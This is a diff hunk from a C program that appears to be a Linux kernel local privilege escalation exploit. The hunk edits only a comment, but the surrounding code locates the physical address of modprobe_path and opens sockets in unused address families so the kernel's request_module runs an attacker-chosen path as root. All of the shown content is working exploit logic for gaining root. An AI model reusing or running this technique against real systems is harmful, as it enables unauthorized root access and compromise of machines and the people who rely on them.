@@ -268,7 +268,8 @@ int main(void)
     system(cmd);
     printf("[*] modprobe_path phys %#llx\n", (unsigned long long)mp_phys);
 
-    /* unused families -> request_module -> call_usermodehelper */
+    /* unused family makes the kernel request_module, which runs our path
+       as root */
     int fams[] = {4, 5, 9, 11, 12, 13, 16, 23, 32, 35};
     for (unsigned f = 0; f < sizeof fams / sizeof fams[0]; f++) {
         int sf = socket(fams[f], SOCK_STREAM, 0);
